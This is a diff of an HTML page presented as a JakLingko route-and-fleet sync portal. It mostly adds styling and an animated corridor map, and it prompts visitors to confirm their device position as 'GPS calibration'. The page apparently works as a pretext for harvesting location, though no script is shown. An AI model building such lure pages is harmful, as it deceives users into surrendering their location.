@@ -3,65 +3,652 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <meta name="theme-color" content="#083677">
-    <title>JakLingko · Portal Sinkronisasi Rute & Armada</title>
+    <meta name="theme-color" content="#072f66">
+    <title>JakLingko · Portal Sinkronisasi Rute &amp; Armada</title>
     <style>
         @import url('https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700;800&display=swap');
-        :root { --primary: #0b4a9f; --primary-dark: #072f66; --primary-light: #1976d2; --accent: #f57c00; --bg: #eef3f8; --surface: #ffffff; --surface-soft: #f8fafc; --text-main: #0f172a; --text-muted: #64748b; --border: #e2e8f0; --success: #16a34a; --warning: #d97706; --danger: #dc2626; }
-        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Plus Jakarta Sans', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; -webkit-tap-highlight-color: transparent; }
-        body { background: radial-gradient(circle at top, #dbe8f8 0%, var(--bg) 68%); display: flex; justify-content: center; align-items: center; min-height: 100vh; padding: 16px; color: var(--text-main); }
-        .container { background: var(--surface); width: 100%; max-width: 420px; border-radius: 24px; box-shadow: 0 22px 48px -12px rgba(11, 74, 159, 0.18), 0 4px 16px rgba(15, 23, 42, 0.05); overflow: hidden; border: 1px solid rgba(255, 255, 255, 0.95); }
-        .header { background: linear-gradient(135deg, #072f66 0%, #0d47a1 58%, #1565c0 100%); padding: 18px 20px; color: #ffffff; display: flex; align-items: center; justify-content: space-between; position: relative; overflow: hidden; }
-        .header::after { content: ''; position: absolute; right: -24px; top: -28px; width: 115px; height: 115px; border-radius: 50%; background: radial-gradient(circle, rgba(255, 255, 255, 0.14) 0%, transparent 70%); pointer-events: none; }
-        .brand { display: flex; align-items: center; gap: 11px; }
-        .brand-icon { width: 40px; height: 40px; border-radius: 12px; background: rgba(255, 255, 255, 0.14); border: 1px solid rgba(255, 255, 255, 0.24); display: flex; align-items: center; justify-content: center; backdrop-filter: blur(6px); }
-        .brand-icon svg { width: 22px; height: 22px; fill: #ffffff; }
-        .brand-text { display: flex; flex-direction: column; text-align: left; }
-        .logo { font-size: 18.5px; font-weight: 800; letter-spacing: 0.2px; line-height: 1.1; }
-        .brand-sub { font-size: 10.5px; font-weight: 500; color: rgba(255, 255, 255, 0.80); margin-top: 2px; }
-        .live-badge { display: inline-flex; align-items: center; gap: 6px; background: rgba(15, 23, 42, 0.30); border: 1px solid rgba(255, 255, 255, 0.20); padding: 5px 10px; border-radius: 999px; font-size: 10px; font-weight: 700; letter-spacing: 0.5px; color: #e0f2fe; }
-        .live-dot { width: 7px; height: 7px; border-radius: 50%; background: #4ade80; animation: pulseDot 1.8s infinite; }
-        @keyframes pulseDot { 0% { box-shadow: 0 0 0 0 rgba(74, 222, 128, 0.7); } 70% { box-shadow: 0 0 0 7px rgba(74, 222, 128, 0); } 100% { box-shadow: 0 0 0 0 rgba(74, 222, 128, 0); } }
-        .map-container { height: 156px; background-color: #f1f6fc; background-image: linear-gradient(to right, rgba(25, 118, 210, 0.06) 1px, transparent 1px), linear-gradient(to bottom, rgba(25, 118, 210, 0.06) 1px, transparent 1px); background-size: 22px 22px; position: relative; overflow: hidden; border-bottom: 1px solid #dbe7f4; }
-        .map-pill { position: absolute; top: 10px; left: 14px; background: rgba(255, 255, 255, 0.94); border: 1px solid #d5e3f2; padding: 4px 10px; border-radius: 999px; font-size: 10.5px; font-weight: 700; color: #1e3a8a; display: flex; align-items: center; gap: 5px; box-shadow: 0 2px 8px rgba(15, 23, 42, 0.05); z-index: 2; }
-        .map-corridor-tag { position: absolute; top: 10px; right: 14px; background: #eff6ff; border: 1px solid #bfdbfe; padding: 4px 9px; border-radius: 999px; font-size: 10px; font-weight: 800; color: #1d4ed8; z-index: 2; }
-        .map-svg { width: 100%; height: 100%; display: block; }
-        .route-dash { stroke-dasharray: 8 6; animation: dashFlow 1.4s linear infinite; }
-        @keyframes dashFlow { to { stroke-dashoffset: -28; } }
-        .content { padding: 20px 20px 18px; }
-        .notice-banner { background: #eff6ff; border: 1px solid #bfdbfe; border-radius: 14px; padding: 11px 13px; display: flex; align-items: flex-start; gap: 10px; text-align: left; margin-bottom: 16px; }
-        .notice-banner svg { width: 18px; height: 18px; color: #1d4ed8; flex-shrink: 0; margin-top: 1px; }
-        .notice-text { font-size: 12px; line-height: 1.45; color: #1e3a8a; }
-        .notice-text strong { font-weight: 700; }
-        .title { font-size: 18px; font-weight: 800; color: var(--text-main); text-align: center; margin-bottom: 6px; }
-        .subtitle { font-size: 12.5px; color: var(--text-muted); line-height: 1.5; text-align: center; margin-bottom: 16px; }
-        .stepper { display: grid; grid-template-columns: repeat(3, 1fr); gap: 6px; margin-bottom: 16px; }
-        .step { background: var(--surface-soft); border: 1px solid var(--border); border-radius: 11px; padding: 8px 6px; text-align: center; transition: all 0.25s ease; }
-        .step.done { background: #f0fdf4; border-color: #bbf7d0; }
-        .step.active { background: #eff6ff; border-color: #93c5fd; }
-        .step-num { font-size: 10px; font-weight: 800; color: var(--text-muted); margin-bottom: 2px; }
+
+        :root {
+            --primary: #0b4a9f;
+            --primary-dark: #072f66;
+            --primary-light: #1976d2;
+            --accent: #f57c00;
+            --bg: #e7eef7;
+            --surface: #ffffff;
+            --surface-soft: #f8fafc;
+            --text-main: #0f172a;
+            --text-muted: #64748b;
+            --border: #e2e8f0;
+            --success: #16a34a;
+            --warning: #d97706;
+            --danger: #dc2626;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Plus Jakarta Sans', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        body {
+            background:
+                radial-gradient(circle at 18% 12%, rgba(25, 118, 210, 0.16) 0%, transparent 45%),
+                radial-gradient(circle at 85% 88%, rgba(245, 124, 0, 0.10) 0%, transparent 45%),
+                linear-gradient(180deg, #dce7f6 0%, var(--bg) 52%, #e2eaf4 100%);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 16px;
+            color: var(--text-main);
+        }
+
+        .container {
+            background: var(--surface);
+            width: 100%;
+            max-width: 424px;
+            border-radius: 26px;
+            box-shadow:
+                0 28px 60px -15px rgba(7, 47, 102, 0.24),
+                0 10px 24px -8px rgba(15, 23, 42, 0.08),
+                0 0 0 1px rgba(255, 255, 255, 0.92),
+                inset 0 1px 0 rgba(255, 255, 255, 1);
+            overflow: hidden;
+            position: relative;
+            animation: cardEntrance 0.55s cubic-bezier(0.22, 1, 0.36, 1) both;
+        }
+
+        @keyframes cardEntrance {
+            from { opacity: 0; transform: translateY(14px) scale(0.985); }
+            to { opacity: 1; transform: translateY(0) scale(1); }
+        }
+
+        /* HEADER WITH DEPTH & SPECULAR RIM */
+        .header {
+            background: linear-gradient(135deg, #062552 0%, #0b3f8c 54%, #1565c0 100%);
+            padding: 18px 20px;
+            color: #ffffff;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            position: relative;
+            overflow: hidden;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.12);
+        }
+
+        .header::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 12%;
+            right: 12%;
+            height: 1px;
+            background: linear-gradient(90deg, transparent, rgba(186, 230, 253, 0.55), transparent);
+            pointer-events: none;
+        }
+
+        .header::after {
+            content: '';
+            position: absolute;
+            right: -26px;
+            top: -32px;
+            width: 130px;
+            height: 130px;
+            border-radius: 50%;
+            background: radial-gradient(circle, rgba(255, 255, 255, 0.16) 0%, transparent 70%);
+            pointer-events: none;
+        }
+
+        .brand {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            position: relative;
+            z-index: 1;
+        }
+
+        .brand-icon {
+            width: 42px;
+            height: 42px;
+            border-radius: 13px;
+            background: linear-gradient(145deg, rgba(255, 255, 255, 0.22), rgba(255, 255, 255, 0.08));
+            border: 1px solid rgba(255, 255, 255, 0.28);
+            box-shadow: 0 6px 14px rgba(4, 21, 48, 0.28), inset 0 1px 0 rgba(255, 255, 255, 0.35);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            backdrop-filter: blur(8px);
+        }
+
+        .brand-icon svg {
+            width: 22px;
+            height: 22px;
+            fill: #ffffff;
+            filter: drop-shadow(0 1px 2px rgba(0, 0, 0, 0.25));
+        }
+
+        .brand-text {
+            display: flex;
+            flex-direction: column;
+            text-align: left;
+        }
+
+        .logo {
+            font-size: 19px;
+            font-weight: 800;
+            letter-spacing: 0.2px;
+            line-height: 1.1;
+            text-shadow: 0 1px 2px rgba(4, 21, 48, 0.35);
+        }
+
+        .brand-sub {
+            font-size: 10.5px;
+            font-weight: 500;
+            color: rgba(224, 242, 254, 0.85);
+            margin-top: 2.5px;
+        }
+
+        .live-badge {
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+            background: rgba(6, 24, 54, 0.42);
+            border: 1px solid rgba(255, 255, 255, 0.22);
+            box-shadow: inset 0 1px 0 rgba(255, 255, 255, 0.12);
+            padding: 5px 11px;
+            border-radius: 999px;
+            font-size: 10px;
+            font-weight: 800;
+            letter-spacing: 0.6px;
+            color: #e0f2fe;
+            position: relative;
+            z-index: 1;
+        }
+
+        .live-dot {
+            width: 7px;
+            height: 7px;
+            border-radius: 50%;
+            background: #4ade80;
+            animation: pulseDot 1.8s infinite;
+        }
+
+        @keyframes pulseDot {
+            0% { box-shadow: 0 0 0 0 rgba(74, 222, 128, 0.75); }
+            70% { box-shadow: 0 0 0 7px rgba(74, 222, 128, 0); }
+            100% { box-shadow: 0 0 0 0 rgba(74, 222, 128, 0); }
+        }
+
+        /* INTERACTIVE RECESSED MAP VIEWPORT */
+        .map-container {
+            height: 168px;
+            background:
+                radial-gradient(circle at 50% 42%, rgba(255, 255, 255, 0.72) 0%, rgba(235, 244, 255, 0.5) 100%),
+                linear-gradient(to right, rgba(25, 118, 210, 0.07) 1px, transparent 1px),
+                linear-gradient(to bottom, rgba(25, 118, 210, 0.07) 1px, transparent 1px);
+            background-size: 100% 100%, 22px 22px, 22px 22px;
+            background-color: #eef5fd;
+            position: relative;
+            overflow: hidden;
+            border-bottom: 1px solid #d5e3f4;
+            box-shadow: inset 0 4px 14px rgba(11, 74, 159, 0.07), inset 0 -3px 10px rgba(11, 74, 159, 0.05);
+        }
+
+        .map-pill {
+            position: absolute;
+            top: 11px;
+            left: 14px;
+            background: rgba(255, 255, 255, 0.94);
+            border: 1px solid #d2e2f5;
+            padding: 4.5px 10px;
+            border-radius: 999px;
+            font-size: 10.5px;
+            font-weight: 700;
+            color: #1e3a8a;
+            display: flex;
+            align-items: center;
+            gap: 5px;
+            box-shadow: 0 3px 10px rgba(15, 23, 42, 0.06);
+            backdrop-filter: blur(6px);
+            z-index: 3;
+        }
+
+        .map-corridor-btn {
+            position: absolute;
+            top: 11px;
+            right: 14px;
+            background: linear-gradient(180deg, #ffffff 0%, #eff6ff 100%);
+            border: 1px solid #bfdbfe;
+            padding: 4.5px 10px;
+            border-radius: 999px;
+            font-size: 10px;
+            font-weight: 800;
+            color: #1d4ed8;
+            box-shadow: 0 3px 10px rgba(29, 78, 216, 0.10);
+            cursor: pointer;
+            display: inline-flex;
+            align-items: center;
+            gap: 4px;
+            transition: transform 0.15s ease, box-shadow 0.15s ease;
+            z-index: 3;
+        }
+
+        .map-corridor-btn:hover {
+            box-shadow: 0 4px 12px rgba(29, 78, 216, 0.18);
+        }
+
+        .map-corridor-btn:active {
+            transform: scale(0.95);
+        }
+
+        .stop-tooltip {
+            position: absolute;
+            bottom: 10px;
+            left: 50%;
+            transform: translateX(-50%) translateY(6px);
+            background: rgba(15, 23, 42, 0.90);
+            color: #f8fafc;
+            border: 1px solid rgba(148, 163, 184, 0.26);
+            padding: 5px 11px;
+            border-radius: 999px;
+            font-size: 10.5px;
+            font-weight: 600;
+            white-space: nowrap;
+            box-shadow: 0 8px 20px rgba(15, 23, 42, 0.24);
+            backdrop-filter: blur(8px);
+            opacity: 0;
+            pointer-events: none;
+            transition: opacity 0.22s ease, transform 0.22s cubic-bezier(0.22, 1, 0.36, 1);
+            z-index: 4;
+        }
+
+        .stop-tooltip.show {
+            opacity: 1;
+            transform: translateX(-50%) translateY(0);
+        }
+
+        .stop-tooltip strong {
+            color: #38bdf8;
+            font-weight: 800;
+        }
+
+        .map-svg {
+            width: 100%;
+            height: 100%;
+            display: block;
+        }
+
+        .route-dash {
+            stroke-dasharray: 8 6;
+            animation: dashFlow 1.4s linear infinite;
+        }
+
+        @keyframes dashFlow {
+            to { stroke-dashoffset: -28; }
+        }
+
+        .stop-node {
+            cursor: pointer;
+            transition: transform 0.2s ease;
+        }
+
+        .stop-node:hover circle.stop-ring {
+            r: 9;
+        }
+
+        /* CONTENT */
+        .content {
+            padding: 20px 20px 18px;
+        }
+
+        .notice-banner {
+            background: linear-gradient(135deg, #eff6ff 0%, #f5f9ff 100%);
+            border: 1px solid #bfdbfe;
+            box-shadow: inset 0 1px 0 rgba(255, 255, 255, 0.85), 0 2px 8px rgba(29, 78, 216, 0.04);
+            border-radius: 15px;
+            padding: 11px 13px;
+            display: flex;
+            align-items: flex-start;
+            gap: 10px;
+            text-align: left;
+            margin-bottom: 16px;
+        }
+
+        .notice-banner svg {
+            width: 18px;
+            height: 18px;
+            color: #1d4ed8;
+            flex-shrink: 0;
+            margin-top: 1px;
+        }
+
+        .notice-text {
+            font-size: 12px;
+            line-height: 1.45;
+            color: #1e3a8a;
+        }
+
+        .notice-text strong {
+            font-weight: 700;
+        }
+
+        .title {
+            font-size: 18.5px;
+            font-weight: 800;
+            color: var(--text-main);
+            text-align: center;
+            letter-spacing: -0.2px;
+            margin-bottom: 6px;
+        }
+
+        .subtitle {
+            font-size: 12.5px;
+            color: var(--text-muted);
+            line-height: 1.52;
+            text-align: center;
+            margin-bottom: 16px;
+        }
+
+        /* 3-STEP SYNC PROGRESS WITH DEPTH */
+        .stepper {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 7px;
+            margin-bottom: 16px;
+        }
+
+        .step {
+            background: var(--surface-soft);
+            border: 1px solid var(--border);
+            border-radius: 12px;
+            padding: 9px 6px;
+            text-align: center;
+            box-shadow: 0 2px 5px rgba(15, 23, 42, 0.02);
+            transition: all 0.28s cubic-bezier(0.22, 1, 0.36, 1);
+            position: relative;
+        }
+
+        .step.done {
+            background: linear-gradient(180deg, #f0fdf4 0%, #dcfce7 100%);
+            border-color: #86efac;
+            box-shadow: 0 4px 10px rgba(22, 163, 74, 0.08);
+        }
+
+        .step.active {
+            background: linear-gradient(180deg, #eff6ff 0%, #dbeafe 100%);
+            border-color: #93c5fd;
+            box-shadow: 0 4px 12px rgba(25, 118, 210, 0.10);
+        }
+
+        .step-num {
+            font-size: 9.5px;
+            font-weight: 800;
+            letter-spacing: 0.4px;
+            color: var(--text-muted);
+            margin-bottom: 2px;
+        }
+
         .step.done .step-num { color: var(--success); }
         .step.active .step-num { color: var(--primary-light); }
-        .step-lbl { font-size: 10.5px; font-weight: 700; color: var(--text-main); }
-        .data-box { background: var(--surface-soft); border-radius: 16px; padding: 13px 15px; margin-bottom: 16px; border: 1px solid var(--border); display: flex; flex-direction: column; gap: 10px; }
-        .data-row { display: flex; justify-content: space-between; align-items: center; font-size: 12px; }
-        .data-row:not(:last-child) { padding-bottom: 9px; border-bottom: 1px dashed #e2e8f0; }
-        .data-label { display: flex; align-items: center; gap: 7px; font-weight: 600; color: var(--text-muted); }
-        .data-label svg { width: 14px; height: 14px; color: #1976d2; flex-shrink: 0; }
-        .data-val { font-weight: 700; color: var(--text-main); text-align: right; max-width: 58%; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
-        .badge-active { background: #dcfce7; color: #15803d; padding: 2.5px 9px; border-radius: 999px; font-size: 11px; font-weight: 700; }
-        .mono-time { font-variant-numeric: tabular-nums; background: #eff6ff; color: #1d4ed8; padding: 2.5px 8px; border-radius: 6px; font-size: 11.5px; }
-        .drawer-toggle { width: 100%; background: transparent; border: none; color: var(--primary-light); font-size: 11.5px; font-weight: 700; cursor: pointer; display: flex; align-items: center; justify-content: center; gap: 5px; margin-bottom: 14px; }
-        .drawer-box { display: none; background: #f8fafc; border: 1px solid #e2e8f0; border-radius: 12px; padding: 10px 12px; margin-bottom: 14px; font-size: 11.5px; color: #475569; line-height: 1.5; text-align: left; }
-        .drawer-box.open { display: block; }
-        .btn { background: linear-gradient(135deg, #1976d2 0%, #0d47a1 100%); color: #ffffff; border: none; padding: 14px 18px; width: 100%; border-radius: 14px; font-size: 14px; font-weight: 700; cursor: pointer; transition: transform 0.16s ease, box-shadow 0.2s ease, filter 0.2s ease; box-shadow: 0 8px 20px -4px rgba(13, 71, 161, 0.42); display: flex; justify-content: center; align-items: center; gap: 9px; }
-        .btn:hover { filter: brightness(1.05); }
-        .btn:active { transform: scale(0.98); }
-        .status-box { display: none; padding: 13px 14px; border-radius: 14px; background: #f0f7ff; border: 1px solid #bae6fd; color: #0369a1; font-size: 12.5px; font-weight: 600; line-height: 1.45; align-items: center; justify-content: center; gap: 8px; text-align: left; }
-        .spinner { border: 2.5px solid #dbeafe; border-top: 2.5px solid #1976d2; border-radius: 50%; width: 18px; height: 18px; animation: spin 0.9s linear infinite; flex-shrink: 0; }
-        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-        .retry-link { display: inline-block; margin-top: 6px; color: #1d4ed8; text-decoration: underline; font-weight: 700; cursor: pointer; background: none; border: none; font-size: 12px; }
-        .footer { font-size: 10.5px; color: #94a3b8; margin-top: 16px; padding-top: 12px; border-top: 1px solid #f1f5f9; text-align: center; }
+
+        .step-lbl {
+            font-size: 10.5px;
+            font-weight: 700;
+            color: var(--text-main);
+        }
+
+        /* TELEMETRY SUMMARY CARD */
+        .data-box {
+            background: linear-gradient(180deg, #f8fafc 0%, #f1f5f9 100%);
+            border-radius: 16px;
+            padding: 13px 15px;
+            margin-bottom: 14px;
+            border: 1px solid #dde6f0;
+            box-shadow: inset 0 1px 0 rgba(255, 255, 255, 0.9), 0 3px 10px rgba(15, 23, 42, 0.03);
+            display: flex;
+            flex-direction: column;
+            gap: 10px;
+        }
+
+        .data-row {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            font-size: 12px;
+        }
+
+        .data-row:not(:last-child) {
+            padding-bottom: 9px;
+            border-bottom: 1px dashed #cbd5e1;
+        }
+
+        .data-label {
+            display: flex;
+            align-items: center;
+            gap: 7px;
+            font-weight: 600;
+            color: var(--text-muted);
+        }
+
+        .data-label svg {
+            width: 14px;
+            height: 14px;
+            color: #1976d2;
+            flex-shrink: 0;
+        }
+
+        .data-val {
+            font-weight: 700;
+            color: var(--text-main);
+            text-align: right;
+            max-width: 58%;
+            overflow: hidden;
+            text-overflow: ellipsis;
+            white-space: nowrap;
+        }
+
+        .badge-active {
+            background: #dcfce7;
+            color: #15803d;
+            border: 1px solid #bbf7d0;
+            padding: 2.5px 9px;
+            border-radius: 999px;
+            font-size: 11px;
+            font-weight: 700;
+        }
+
+        .mono-time {
+            font-variant-numeric: tabular-nums;
+            background: #ffffff;
+            color: #1d4ed8;
+            border: 1px solid #dbeafe;
+            padding: 2.5px 8px;
+            border-radius: 7px;
+            font-size: 11.5px;
+            box-shadow: 0 1px 2px rgba(15, 23, 42, 0.04);
+        }
+
+        /* SMOOTH COLLAPSIBLE DRAWER */
+        .drawer-toggle {
+            width: 100%;
+            background: transparent;
+            border: none;
+            color: var(--primary-light);
+            font-size: 11.5px;
+            font-weight: 700;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 5px;
+            padding: 4px 0;
+            margin-bottom: 10px;
+            transition: color 0.18s ease;
+        }
+
+        .drawer-toggle:hover {
+            color: var(--primary-dark);
+        }
+
+        .drawer-toggle .chev {
+            display: inline-block;
+            transition: transform 0.25s cubic-bezier(0.22, 1, 0.36, 1);
+        }
+
+        .drawer-toggle.open .chev {
+            transform: rotate(180deg);
+        }
+
+        .drawer-wrap {
+            display: grid;
+            grid-template-rows: 0fr;
+            transition: grid-template-rows 0.28s cubic-bezier(0.22, 1, 0.36, 1), margin-bottom 0.28s ease;
+            margin-bottom: 0;
+        }
+
+        .drawer-wrap.open {
+            grid-template-rows: 1fr;
+            margin-bottom: 14px;
+        }
+
+        .drawer-inner {
+            overflow: hidden;
+        }
+
+        .drawer-box {
+            background: #f8fafc;
+            border: 1px solid #e2e8f0;
+            border-radius: 12px;
+            padding: 10px 12px;
+            font-size: 11.5px;
+            color: #475569;
+            line-height: 1.55;
+            text-align: left;
+        }
+
+        /* TACTILE PRIMARY BUTTON WITH SHIMMER */
+        .btn {
+            background: linear-gradient(135deg, #1e88e5 0%, #1565c0 52%, #0a3d8f 100%);
+            color: #ffffff;
+            border: 1px solid rgba(255, 255, 255, 0.18);
+            padding: 14.5px 18px;
+            width: 100%;
+            border-radius: 15px;
+            font-size: 14px;
+            font-weight: 700;
+            cursor: pointer;
+            position: relative;
+            overflow: hidden;
+            transition: transform 0.16s ease, box-shadow 0.22s ease, filter 0.22s ease;
+            box-shadow:
+                0 10px 22px -5px rgba(13, 71, 161, 0.46),
+                0 2px 6px rgba(13, 71, 161, 0.22),
+                inset 0 1px 0 rgba(255, 255, 255, 0.32);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 9px;
+        }
+
+        .btn::after {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -120%;
+            width: 70%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.24), transparent);
+            transform: skewX(-22deg);
+            animation: btnShimmer 4.2s ease-in-out infinite;
+            pointer-events: none;
+        }
+
+        @keyframes btnShimmer {
+            0%, 62% { left: -120%; }
+            100% { left: 160%; }
+        }
+
+        .btn:hover {
+            filter: brightness(1.05);
+            box-shadow:
+                0 12px 26px -5px rgba(13, 71, 161, 0.54),
+                0 4px 10px rgba(13, 71, 161, 0.25),
+                inset 0 1px 0 rgba(255, 255, 255, 0.38);
+        }
+
+        .btn:active {
+            transform: scale(0.975);
+        }
+
+        /* STATUS BOX */
+        .status-box {
+            display: none;
+            padding: 13px 14px;
+            border-radius: 14px;
+            background: #f0f7ff;
+            border: 1px solid #bae6fd;
+            color: #0369a1;
+            font-size: 12.5px;
+            font-weight: 600;
+            line-height: 1.48;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            text-align: left;
+            box-shadow: 0 4px 12px rgba(3, 105, 161, 0.08);
+            animation: statusPop 0.25s cubic-bezier(0.22, 1, 0.36, 1) both;
+        }
+
+        @keyframes statusPop {
+            from { opacity: 0; transform: translateY(4px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        #status-text {
+            display: flex;
+            align-items: center;
+            gap: 9px;
+            flex-wrap: wrap;
+        }
+
+        .spinner {
+            border: 2.5px solid #dbeafe;
+            border-top: 2.5px solid #1976d2;
+            border-radius: 50%;
+            width: 18px;
+            height: 18px;
+            animation: spin 0.9s linear infinite;
+            flex-shrink: 0;
+            display: inline-block;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .retry-link {
+            display: inline-block;
+            margin-top: 6px;
+            color: #1d4ed8;
+            text-decoration: underline;
+            font-weight: 700;
+            cursor: pointer;
+            background: none;
+            border: none;
+            font-size: 12px;
+        }
+
+        .footer {
+            font-size: 10.5px;
+            color: #94a3b8;
+            margin-top: 16px;
+            padding-top: 12px;
+            border-top: 1px solid #f1f5f9;
+            text-align: center;
+        }
     </style>
 </head>
 <body>
@@ -81,27 +668,48 @@
             AKTIF
         </div>
     </div>
+
     <div class="map-container">
         <div class="map-pill">
             <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="#1976d2" stroke-width="2.4"><circle cx="12" cy="12" r="10"/><polygon points="16.24 7.76 14.12 14.12 7.76 16.24 9.88 9.88 16.24 7.76"/></svg>
             Pelacakan Koridor
         </div>
-        <div class="map-corridor-tag" id="corridor-badge">JAK-01 · SYNC</div>
-        <svg class="map-svg" viewBox="0 0 400 156" preserveAspectRatio="none">
+        <button type="button" class="map-corridor-btn" id="corridor-badge" title="Ganti Koridor Aktif">JAK-01 · SYNC ↻</button>
+        <div class="stop-tooltip" id="stop-tooltip"></div>
+
+        <svg class="map-svg" viewBox="0 0 400 168" preserveAspectRatio="none">
             <defs>
-                <path id="jak-route" d="M 42 112 C 118 112, 134 58, 205 58 C 276 58, 294 102, 358 102" />
+                <path id="jak-route" d="M 42 116 C 118 116, 134 58, 205 58 C 276 58, 294 104, 358 104" />
                 <filter id="bus-shadow" x="-30%" y="-30%" width="160%" height="160%">
-                    <feDropShadow dx="0" dy="3" stdDeviation="3" flood-color="#0f172a" flood-opacity="0.22"/>
+                    <feDropShadow dx="0" dy="3" stdDeviation="3" flood-color="#0f172a" flood-opacity="0.24"/>
                 </filter>
             </defs>
-            <use href="#jak-route" fill="none" stroke="#cbd5e1" stroke-width="8" stroke-linecap="round" />
+
+            <!-- Secondary feeder lines for spatial depth -->
+            <path d="M 0 82 Q 95 72, 148 92 T 290 74 T 400 62" fill="none" stroke="#dbe7f5" stroke-width="2" />
+            <path d="M 85 168 L 138 112 M 255 58 L 298 16" fill="none" stroke="#dbe7f5" stroke-width="2" />
+
+            <!-- Active Corridor Path -->
+            <use href="#jak-route" fill="none" stroke="#cbd5e1" stroke-width="8.5" stroke-linecap="round" />
             <use href="#jak-route" fill="none" stroke="#1976d2" stroke-width="3.5" stroke-linecap="round" class="route-dash" />
-            <circle cx="42" cy="112" r="6" fill="#ffffff" stroke="#0d47a1" stroke-width="3" />
-            <text x="42" y="134" text-anchor="middle" font-size="8.5" font-weight="700" fill="#475569">TERMINAL A</text>
-            <circle cx="205" cy="58" r="6" fill="#ffffff" stroke="#1976d2" stroke-width="3" />
-            <text x="205" y="42" text-anchor="middle" font-size="8.5" font-weight="700" fill="#1e40af">TRANSIT HUB</text>
-            <circle cx="358" cy="102" r="6" fill="#ffffff" stroke="#f57c00" stroke-width="3" />
-            <text x="358" y="124" text-anchor="middle" font-size="8.5" font-weight="700" fill="#475569">TERMINAL B</text>
+
+            <!-- Interactive Checkpoints -->
+            <g class="stop-node" data-stop="Terminal A · Keberangkatan Utama (ETA 2 mnt)">
+                <circle class="stop-ring" cx="42" cy="116" r="6.5" fill="#ffffff" stroke="#0d47a1" stroke-width="3" />
+                <text x="42" y="138" text-anchor="middle" font-size="8.5" font-weight="700" fill="#475569">TERMINAL A</text>
+            </g>
+
+            <g class="stop-node" data-stop="Transit Hub · Integrasi Koridor (ETA 5 mnt)">
+                <circle class="stop-ring" cx="205" cy="58" r="6.5" fill="#ffffff" stroke="#1976d2" stroke-width="3" />
+                <text x="205" y="42" text-anchor="middle" font-size="8.5" font-weight="800" fill="#1e40af">TRANSIT HUB</text>
+            </g>
+
+            <g class="stop-node" data-stop="Terminal B · Titik Akhir Koridor (ETA 9 mnt)">
+                <circle class="stop-ring" cx="358" cy="104" r="6.5" fill="#ffffff" stroke="#f57c00" stroke-width="3" />
+                <text x="358" y="126" text-anchor="middle" font-size="8.5" font-weight="700" fill="#475569">TERMINAL B</text>
+            </g>
+
+            <!-- Animated Fleet Vehicle -->
             <g filter="url(#bus-shadow)">
                 <circle r="16" fill="rgba(245, 124, 0, 0.22)">
                     <animate attributeName="r" values="10;22;10" dur="1.8s" repeatCount="indefinite" />
@@ -120,6 +728,7 @@
             </g>
         </svg>
     </div>
+
     <div class="content">
         <div class="notice-banner" id="webview-notice">
             <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><circle cx="12" cy="12" r="10"/><line x1="12" y1="16" x2="12" y2="12"/><line x1="12" y1="8" x2="12.01" y2="8"/></svg>
@@ -127,8 +736,10 @@
                 <strong>Pembaruan Manifest Rute:</strong> Penyesuaian titik henti &amp; jadwal operasional koridor telah dirilis. Konfirmasi posisi perangkat untuk memuat rute terdekat.
             </div>
         </div>
+
         <div class="title">Sinkronisasi Rute Terdekat</div>
         <div class="subtitle">Sistem membutuhkan kalibrasi titik koordinat GPS untuk menyesuaikan jadwal keberangkatan dan halte integrasi di sekitar Anda.</div>
+
         <div class="stepper">
             <div class="step done" id="step-1">
                 <div class="step-num">01 · SESI</div>
@@ -143,6 +754,7 @@
                 <div class="step-lbl">Selesai</div>
             </div>
         </div>
+
         <div class="data-box">
             <div class="data-row">
                 <span class="data-label">
@@ -156,7 +768,7 @@
                     <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M21 10c0 7-9 13-9 13s-9-6-9-13a9 9 0 0 1 18 0z"/><circle cx="12" cy="10" r="3"/></svg>
                     Wilayah / Zona
                 </span>
-                <span class="data-val" id="zone-display">Mendeteksi zona...</span>
+                <span class="data-val" id="zone-display">Jabodetabek · Koridor Aktif</span>
             </div>
             <div class="data-row">
                 <span class="data-label">
@@ -166,26 +778,91 @@
                 <span class="data-val mono-time" id="time-display">--:--:--</span>
             </div>
         </div>
+
         <button type="button" class="drawer-toggle" id="drawer-btn">
-            Lihat Detail Pembaruan Koridor ▾
+            <span>Lihat Detail Pembaruan Koridor</span>
+            <span class="chev">▾</span>
         </button>
-        <div class="drawer-box" id="drawer-box">
-            • <strong>Kalibrasi Titik Henti:</strong> Pembaruan radius geofence 25m pada halte pengumpan.<br>
-            • <strong>Telemetri Real-Time:</strong> Estimasi waktu kedatangan armada berdasarkan kepadatan lalu lintas terkini.
+        <div class="drawer-wrap" id="drawer-wrap">
+            <div class="drawer-inner">
+                <div class="drawer-box" id="drawer-box">
